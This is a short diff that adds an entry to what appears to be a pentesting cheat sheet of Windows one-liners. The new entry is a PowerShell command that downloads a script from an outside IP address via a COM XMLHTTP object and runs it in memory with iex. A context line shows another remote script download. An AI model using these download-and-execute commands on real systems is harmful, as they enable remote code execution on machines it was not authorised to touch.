@@ -130,6 +130,10 @@
 
     iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
 
+⭕ Download cmdlet to target machine 🔑 **Privileges:** UserLand
+
+    $h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://10.10.14.9:8000/ipw.ps1',$false);$h.send();iex $h.responseText
+
 ⭕ Fetch HTML headers 🔑 **Privileges:** UserLand
 
     cmd /c curl --head "https://example.com"
